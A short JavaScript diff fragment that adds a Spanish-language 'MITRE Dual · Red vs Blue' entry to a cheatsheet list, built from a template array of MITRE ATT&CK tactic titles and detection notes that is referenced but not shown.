+  if (Array.isArray(CHEATSHEET_ITEMS) && !CHEATSHEET_ITEMS.some(c => c.cat === 'MITRE Dual · Red vs Blue')) {
+    CHEATSHEET_ITEMS.push({
+      cat: 'MITRE Dual · Red vs Blue',
+      title: 'Matriz Completa (12 Tácticas): Ataque Red vs. Detección Blue',
+      code: MITRE_PROCEDURAL_TEMPLATES.map(t => `• [${t.mitre}] ${t.title}: ${t.xray}`).join('\n')
+    });
+  }
+})();
